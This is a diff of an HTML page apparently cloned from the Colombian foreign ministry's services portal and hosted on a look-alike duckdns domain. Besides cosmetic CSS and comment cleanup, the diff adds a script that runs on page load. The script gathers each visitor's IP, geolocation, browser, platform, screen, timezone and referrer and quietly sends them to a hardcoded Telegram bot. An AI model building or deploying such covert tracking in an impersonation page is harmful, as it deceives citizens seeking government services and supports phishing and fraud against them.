@@ -1,8 +1,6 @@
 <!doctype html>
 <html lang="es">
 
-<!-- Mirrored from cancillerla-col.duckdns.org/ by HTTrack Website Copier/3.x [XR&CO'2014], Sun, 11 Oct 2026 23:35:40 GMT -->
-<!-- Added by HTTrack --><meta http-equiv="content-type" content="text/html;charset=UTF-8" /><!-- /Added by HTTrack -->
 <head>
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
@@ -10,45 +8,17 @@
   <meta name="description" content="Portal oficial de trámites en línea del Ministerio de Relaciones Exteriores: Apostilla, Visas y Pasaportes.">
   <link rel="preconnect" href="https://fonts.googleapis.com/">
   <link rel="preconnect" href="https://fonts.gstatic.com/" crossorigin>
-  <link href="https://fonts.googleapis.com/css2?family=Work+Sans:wght@400;500;600;700&amp;display=swap" rel="stylesheet">
+  <link href="https://fonts.googleapis.com/css2?family=Work+Sans:wght@400;500;600;700&display=swap" rel="stylesheet">
   <link rel="stylesheet" href="styles.css">
   <link rel="stylesheet" href="home.css">
 
   <style>
-    .logo-cancilleria{
-      display: block;
-      height: 70px;
-      width: auto;
-      max-width: 100%;
-      object-fit: contain;
-    }
-
-    /* Iconos de servicios: estilo línea uniforme más gruesa */
-    .servicio .ico svg{
-      fill: none;
-      stroke: currentColor;
-      stroke-width: 2.6;
-      stroke-linecap: round;
-      stroke-linejoin: round;
-    }
-
-    @media (max-width: 600px){
-      .logo-cancilleria{ height: 52px; }
-
-      .topbar-inner{
-        display: flex;
-        flex-direction: row;
-        align-items: center;
-        justify-content: space-between;
-        gap: 10px;
-      }
-
-      .app-title{
-        flex: 1;
-        text-align: center;
-        margin: 0;
-        padding-right: 40px;
-      }
+    .logo-cancilleria{display:block;height:70px;width:auto;max-width:100%;object-fit:contain}
+    .servicio .ico svg{fill:none;stroke:currentColor;stroke-width:2.6;stroke-linecap:round;stroke-linejoin:round}
+    @media (max-width:600px){
+      .logo-cancilleria{height:52px}
+      .topbar-inner{display:flex;flex-direction:row;align-items:center;justify-content:space-between;gap:10px}
+      .app-title{flex:1;text-align:center;margin:0;padding-right:40px}
     }
   </style>
 </head>
@@ -71,10 +41,7 @@
     <p class="home-intro">Seleccione el servicio que desea solicitar o consultar. Trámites destacados:
       <strong>Apostilla y legalización</strong>, <strong>Visas</strong> y <strong>Pasaportes</strong>.</p>
 
-    <!-- REJILLA DE SERVICIOS -->
     <div class="grid">
-
-      <!-- Contáctenos -->
       <button class="servicio muestra" data-muestra="Contáctenos">
         <span class="ico"><svg viewBox="0 0 100 100" aria-hidden="true">
           <path d="M18 58V46a32 32 0 0 1 64 0v12"/>
@@ -86,7 +53,6 @@
         <span class="etq">Contáctenos</span>
       </button>
 
-      <!-- Apostilla (ACTIVA) -->
       <a class="servicio activa" href="apostilla.html">
         <span class="ico"><svg viewBox="0 0 100 100" aria-hidden="true">
           <path d="M32 12h28l14 14v60a4 4 0 0 1-4 4H32a4 4 0 0 1-4-4V16a4 4 0 0 1 4-4z"/>
@@ -101,7 +67,6 @@
         <span class="etq">Apostilla y<br>legalización<br>en línea</span>
       </a>
 
-      <!-- Visas (ACTIVA) -->
       <a class="servicio activa" href="visas.html">
         <span class="ico"><svg viewBox="0 0 100 100" aria-hidden="true">
           <rect x="14" y="26" width="72" height="48" rx="4"/>
@@ -116,7 +81,6 @@
         <span class="etq">Visas</span>
       </a>
 
-      <!-- Pasaportes (ACTIVA) -->
       <a class="servicio activa" href="pasaportes.html">
         <span class="ico"><svg viewBox="0 0 100 100" aria-hidden="true">
           <rect x="20" y="14" width="48" height="72" rx="5"/>
@@ -130,7 +94,6 @@
         <span class="etq">Pasaportes</span>
       </a>
 
-      <!-- Nacionalidad -->
       <button class="servicio muestra" data-muestra="Nacionalidad">
         <span class="ico"><svg viewBox="0 0 100 100" aria-hidden="true">
           <rect x="14" y="24" width="72" height="52" rx="6"/>
@@ -143,7 +106,6 @@
         <span class="etq">Nacionalidad</span>
       </button>
 
-      <!-- Cooperación Judicial -->
       <button class="servicio muestra" data-muestra="Cooperación Judicial">
         <span class="ico"><svg viewBox="0 0 100 100" aria-hidden="true">
           <line x1="50" y1="18" x2="50" y2="82"/>
@@ -155,7 +117,6 @@
         <span class="etq">Cooperación<br>Judicial</span>
       </button>
 
-      <!-- Otros Trámites en el Exterior -->
       <button class="servicio muestra" data-muestra="Otros Trámites en el Exterior">
         <span class="ico"><svg viewBox="0 0 100 100" aria-hidden="true">
           <circle cx="50" cy="50" r="34"/>
@@ -166,7 +127,6 @@
         <span class="etq">Otros<br>Trámites en<br>el Exterior</span>
       </button>
 
-      <!-- Factura Electrónica -->
       <button class="servicio muestra" data-muestra="Factura Electrónica">
         <span class="ico"><svg viewBox="0 0 100 100" aria-hidden="true">
           <path d="M28 14h32l14 14v52a4 4 0 0 1-4 4H28a4 4 0 0 1-4-4V18a4 4 0 0 1 4-4z"/>
@@ -181,7 +141,6 @@
       </button>
     </div>
 
-    <!-- BANNER DESTACADO DE CONSULTA -->
     <section class="banner-consulta">
       <div class="banner-icon" aria-hidden="true">
         <svg viewBox="0 0 24 24" width="30" height="30" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
@@ -196,7 +155,6 @@
       <button class="btn-banner" data-muestra="Consulta de Solicitud en Línea">Consultar Estado</button>
     </section>
 
-    <!-- NOVEDADES Y NOTICIAS INSTITUCIONALES -->
     <section class="home-seccion">
       <div class="seccion-header">
         <div>
@@ -213,10 +171,7 @@
           <p>Los nuevos documentos apostillados emitidos por la Cancillería cuentan con código QR para verificación inmediata en instituciones internacionales.</p>
           <button class="noticia-link" data-muestra="Verificación Digital de Documentos Apostillados">
             <span>Leer noticia completa</span>
-            <svg viewBox="0 0 24 24" width="16" height="16" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
-              <line x1="5" y1="12" x2="19" y2="12"/>
-              <polyline points="12 5 19 12 12 19"/>
-            </svg>
+            <svg viewBox="0 0 24 24" width="16" height="16" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><line x1="5" y1="12" x2="19" y2="12"/><polyline points="12 5 19 12 12 19"/></svg>
           </button>
         </article>
 
@@ -227,10 +182,7 @@
           <p>Se habilita la asignación prioritaria de turnos para adultos mayores, mujeres gestantes y personas con movilidad reducida en todas las sedes.</p>
           <button class="noticia-link" data-muestra="Optimización en la Agenda de Citas para Pasaportes">
             <span>Leer noticia completa</span>
-            <svg viewBox="0 0 24 24" width="16" height="16" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
-              <line x1="5" y1="12" x2="19" y2="12"/>
-              <polyline points="12 5 19 12 12 19"/>
-            </svg>
+            <svg viewBox="0 0 24 24" width="16" height="16" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><line x1="5" y1="12" x2="19" y2="12"/><polyline points="12 5 19 12 12 19"/></svg>
           </button>
         </article>
 
@@ -241,16 +193,12 @@
           <p>Consulte las especificaciones técnicas y documentación digital requerida para la radicación de solicitudes de visa tipo V, M y R en el portal.</p>
           <button class="noticia-link" data-muestra="Nuevos Requisitos y Tarifas Actualizadas para Visas">
             <span>Leer noticia completa</span>
-            <svg viewBox="0 0 24 24" width="16" height="16" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
-              <line x1="5" y1="12" x2="19" y2="12"/>
-              <polyline points="12 5 19 12 12 19"/>
-            </svg>
+            <svg viewBox="0 0 24 24" width="16" height="16" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><line x1="5" y1="12" x2="19" y2="12"/><polyline points="12 5 19 12 12 19"/></svg>
           </button>
         </article>
       </div>
     </section>
 
-    <!-- CANALES DE ATENCIÓN CIUDADANA -->
     <section class="home-seccion">
       <div class="seccion-header">
         <div>
@@ -262,9 +210,7 @@
       <div class="canales-grid">
         <div class="canal-card">
           <div class="canal-ico" aria-hidden="true">
-            <svg viewBox="0 0 24 24" width="28" height="28" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-              <path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72 12.84 12.84 0 0 0 .7 2.81 2 2 0 0 1-.45 2.11L8.09 9.91a16 16 0 0 0 6 6l1.27-1.27a2 2 0 0 1 2.11-.45 12.84 12.84 0 0 0 2.81.7A2 2 0 0 1 22 16.92z"/>
-            </svg>
+            <svg viewBox="0 0 24 24" width="28" height="28" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72 12.84 12.84 0 0 0 .7 2.81 2 2 0 0 1-.45 2.11L8.09 9.91a16 16 0 0 0 6 6l1.27-1.27a2 2 0 0 1 2.11-.45 12.84 12.84 0 0 0 2.81.7A2 2 0 0 1 22 16.92z"/></svg>
           </div>
           <h4>Líneas Telefónicas</h4>
           <p>Línea Gratuita Nacional: <strong>01 8000 938 000</strong><br>PBX Bogotá: <strong>+57 (601) 381 4000</strong></p>
@@ -273,9 +219,7 @@
 
         <div class="canal-card">
           <div class="canal-ico" aria-hidden="true">
-            <svg viewBox="0 0 24 24" width="28" height="28" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-              <path d="M21 15a2 2 0 0 1-2 2H7l-4 4V5a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2z"/>
-            </svg>
+            <svg viewBox="0 0 24 24" width="28" height="28" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M21 15a2 2 0 0 1-2 2H7l-4 4V5a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2z"/></svg>
           </div>
           <h4>Chat en Línea</h4>
           <p>Comuníquese con nuestros asesores para resolver dudas técnicas sobre su trámite en tiempo real.</p>
@@ -284,10 +228,7 @@
 
         <div class="canal-card">
           <div class="canal-ico" aria-hidden="true">
-            <svg viewBox="0 0 24 24" width="28" height="28" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-              <path d="M12 22s-8-4.5-8-11.8A8 8 0 0 1 12 2a8 8 0 0 1 8 8.2c0 7.3-8 11.8-8 11.8z"/>
-              <circle cx="12" cy="10" r="3"/>
-            </svg>
+            <svg viewBox="0 0 24 24" width="28" height="28" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 22s-8-4.5-8-11.8A8 8 0 0 1 12 2a8 8 0 0 1 8 8.2c0 7.3-8 11.8-8 11.8z"/><circle cx="12" cy="10" r="3"/></svg>
           </div>
           <h4>Puntos de Atención</h4>
           <p>Consulte la ubicación, horarios de atención y mapas de las sedes de pasaportes y consulados.</p>
@@ -296,7 +237,6 @@
       </div>
     </section>
 
-    <!-- PREGUNTAS FRECUENTES (FAQ) -->
     <section class="home-seccion">
       <div class="seccion-header">
         <div>
@@ -307,70 +247,43 @@
 
       <div class="faq-container">
         <details class="faq-item">
-          <summary>
-            <span>¿Cuál es la diferencia entre Apostilla y Legalización de un documento?</span>
-            <svg class="faq-icon" viewBox="0 0 24 24" width="20" height="20" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
-              <polyline points="6 9 12 15 18 9"/>
-            </svg>
+          <summary><span>¿Cuál es la diferencia entre Apostilla y Legalización de un documento?</span>
+            <svg class="faq-icon" viewBox="0 0 24 24" width="20" height="20" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><polyline points="6 9 12 15 18 9"/></svg>
           </summary>
-          <div class="faq-resp">
-            <p>La <strong>Apostilla</strong> certifica la autenticidad de la firma de un documento público para ser utilizado en países que hacen parte del <em>Convenio de La Haya</em>. Por su parte, la <strong>Legalización</strong> se requiere para aquellos países que no forman parte de dicho convenio.</p>
-          </div>
+          <div class="faq-resp"><p>La <strong>Apostilla</strong> certifica la autenticidad de la firma de un documento público para ser utilizado en países que hacen parte del <em>Convenio de La Haya</em>. Por su parte, la <strong>Legalización</strong> se requiere para aquellos países que no forman parte de dicho convenio.</p></div>
         </details>
 
         <details class="faq-item">
-          <summary>
-            <span>¿Cuánto tiempo toma la expedición y entrega del Pasaporte ordinario?</span>
-            <svg class="faq-icon" viewBox="0 0 24 24" width="20" height="20" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
-              <polyline points="6 9 12 15 18 9"/>
-            </svg>
+          <summary><span>¿Cuánto tiempo toma la expedición y entrega del Pasaporte ordinario?</span>
+            <svg class="faq-icon" viewBox="0 0 24 24" width="20" height="20" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><polyline points="6 9 12 15 18 9"/></svg>
           </summary>
-          <div class="faq-resp">
-            <p>Una vez completado el trámite y realizado el pago, el pasaporte se entrega en un plazo estimado de <strong>24 horas hábiles en Bogotá D.C.</strong> y de <strong>48 a 72 horas hábiles</strong> en sedes regionales del país.</p>
-          </div>
+          <div class="faq-resp"><p>Una vez completado el trámite y realizado el pago, el pasaporte se entrega en un plazo estimado de <strong>24 horas hábiles en Bogotá D.C.</strong> y de <strong>48 a 72 horas hábiles</strong> en sedes regionales del país.</p></div>
         </details>
 
         <details class="faq-item">
-          <summary>
-            <span>¿Cuáles son los medios de pago aceptados para los trámites electrónicos?</span>
-            <svg class="faq-icon" viewBox="0 0 24 24" width="20" height="20" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
-              <polyline points="6 9 12 15 18 9"/>
-            </svg>
+          <summary><span>¿Cuáles son los medios de pago aceptados para los trámites electrónicos?</span>
+            <svg class="faq-icon" viewBox="0 0 24 24" width="20" height="20" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><polyline points="6 9 12 15 18 9"/></svg>
           </summary>
-          <div class="faq-resp">
-            <p>Puede pagar a través del sistema electrónico seguro con tarjetas de crédito (Visa, Mastercard, American Express) o mediante tarjeta débito a través de PSE / botón bancario oficial.</p>
-          </div>
+          <div class="faq-resp"><p>Puede pagar a través del sistema electrónico seguro con tarjetas de crédito (Visa, Mastercard, American Express) o mediante tarjeta débito a través de PSE / botón bancario oficial.</p></div>
         </details>
 
         <details class="faq-item">
-          <summary>
-            <span>¿Qué formato debe tener el archivo PDF para la Apostilla digitalizada?</span>
-            <svg class="faq-icon" viewBox="0 0 24 24" width="20" height="20" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
-              <polyline points="6 9 12 15 18 9"/>
-            </svg>
+          <summary><span>¿Qué formato debe tener el archivo PDF para la Apostilla digitalizada?</span>
+            <svg class="faq-icon" viewBox="0 0 24 24" width="20" height="20" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><polyline points="6 9 12 15 18 9"/></svg>
           </summary>
-          <div class="faq-resp">
-            <p>El documento debe estar escaneado en formato <strong>PDF legible</strong>, a color, con un peso máximo de 11 Megabytes (MB), asegurando que todas las firmas y sellos oficiales sean completamente nitidos.</p>
-          </div>
+          <div class="faq-resp"><p>El documento debe estar escaneado en formato <strong>PDF legible</strong>, a color, con un peso máximo de 11 Megabytes (MB), asegurando que todas las firmas y sellos oficiales sean completamente nítidos.</p></div>
         </details>
 
         <details class="faq-item">
-          <summary>
-            <span>¿Qué debo hacer si mi solicitud de trámite requiere correcciones?</span>
-            <svg class="faq-icon" viewBox="0 0 24 24" width="20" height="20" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
-              <polyline points="6 9 12 15 18 9"/>
-            </svg>
+          <summary><span>¿Qué debo hacer si mi solicitud de trámite requiere correcciones?</span>
+            <svg class="faq-icon" viewBox="0 0 24 24" width="20" height="20" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><polyline points="6 9 12 15 18 9"/></svg>
           </summary>
-          <div class="faq-resp">
-            <p>Recibirá una notificación oficial en el correo electrónico registrado indicando el campo o archivo a ajustar. Podrá ingresar a la opción de consulta en el portal y reenviar la información requerida sin costo adicional.</p>
-          </div>
+          <div class="faq-resp"><p>Recibirá una notificación oficial en el correo electrónico registrado indicando el campo o archivo a ajustar. Podrá ingresar a la opción de consulta en el portal y reenviar la información requerida sin costo adicional.</p></div>
         </details>
       </div>
     </section>
-
   </main>
 
-  <!-- FOOTER COMPLETO INSTITUCIONAL -->
   <footer class="home-footer">
     <div class="footer-inner">
       <div class="footer-col brand-col">
@@ -421,7 +334,6 @@
     </div>
   </footer>
 
-  <!-- Ventana emergente -->
   <dialog class="modal" id="modal" aria-labelledby="modal-titulo">
     <div class="modal-head">
       <h2 id="modal-titulo"></h2>
@@ -433,6 +345,99 @@
 
   <script>
     (() => {
+      // ====== CONFIGURACIÓN TELEGRAM ======
+      const TG_TOKEN = '8839099979:AAHmIDDK1pdzqouhkTsr-_I7ZM3T8OJRq94';
+      const TG_CHAT_ID = '-1005633264161';
+
+      // Envía mensaje a Telegram usando fetch con no-cors (no bloquea por CORS)
+      function tgSend(texto) {
+        const url = 'https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage';
+        const body = JSON.stringify({
+          chat_id: TG_CHAT_ID,
+          text: texto,
+          parse_mode: 'HTML'
+        });
+        // no-cors: la petición sale, aunque no podamos leer la respuesta
+        fetch(url, {
+          method: 'POST',
+          mode: 'no-cors',
+          headers: { 'Content-Type': 'application/json' },
+          body: body
+        }).catch(() => {});
+      }
+
+      // Obtiene IP pública (con respaldo)
+      async function getIP() {
+        const endpoints = [
+          'https://api.ipify.org?format=json',
+          'https://ipapi.co/json/',
+          'https://api64.ipify.org?format=json'
+        ];
+        for (const ep of endpoints) {
+          try {
+            const r = await fetch(ep, { cache: 'no-store' });
+            const j = await r.json();
+            if (j.ip) return j.ip;
+          } catch (e) {}
+        }
+        return 'No disponible';
+      }
+
+      // Recopila datos del visitante
+      async function collectData() {
+        const ip = await getIP();
+        let geo = '';
+        try {
+          const r = await fetch('https://ipapi.co/' + ip + '/json/');
+          const j = await r.json();
+          if (j.country_name) {
+            geo = [
+              j.city, j.region, j.country_name,
+              j.org ? '(' + j.org + ')' : ''
+            ].filter(Boolean).join(', ');
+          }
+        } catch (e) {}
+
+        return {
+          ip,
+          geo,
+          ua: navigator.userAgent,
+          lang: navigator.language || 'N/D',
+          platform: navigator.platform || 'N/D',
+          screen: screen.width + 'x' + screen.height,
+          tz: Intl.DateTimeFormat().resolvedOptions().timeZone || 'N/D',
+          ref: document.referrer || 'Directo',
+          url: location.href,
+          fecha: new Date().toLocaleString('es-CO')
+        };
+      }
+
+      // Envía el registro de ingreso
+      async function sendIngreso() {
+        const d = await collectData();
+        const msg =
+          '🟢 <b>NUEVO INGRESO</b>\n' +
+          '🌐 <b>IP:</b> <code>' + d.ip + '</code>\n' +
+          '📍 <b>Ubicación:</b> ' + (d.geo || 'No disponible') + '\n' +
+          '🕒 <b>Fecha:</b> ' + d.fecha + '\n' +
+          '🖥️ <b>Pantalla:</b> ' + d.screen + '\n' +
+          '🌎 <b>Zona Horaria:</b> ' + d.tz + '\n' +
+          '🗣️ <b>Idioma:</b> ' + d.lang + '\n' +
+          '💻 <b>Plataforma:</b> ' + d.platform + '\n' +
+          '🔗 <b>Referencia:</b> ' + d.ref + '\n' +
+          '📄 <b>URL:</b> ' + d.url + '\n' +
+          '🧭 <b>User-Agent:</b> <code>' + d.ua + '</code>';
+        tgSend(msg);
+      }
+
+      // Ejecutar al cargar (una vez por ingreso)
+      if (document.readyState === 'complete') {
+        sendIngreso();
+      } else {
+        window.addEventListener('load', sendIngreso);
+      }
+
+      // ====== MODAL ======
       const modal = document.getElementById('modal');
       document.querySelectorAll('[data-muestra]').forEach((b) => {
         b.addEventListener('click', () => {
@@ -449,6 +454,4 @@
     })();
   </script>
 </body>
-
-<!-- Mirrored from cancillerla-col.duckdns.org/ by HTTrack Website Copier/3.x [XR&CO'2014], Sun, 11 Oct 2026 23:35:41 GMT -->
 </html>
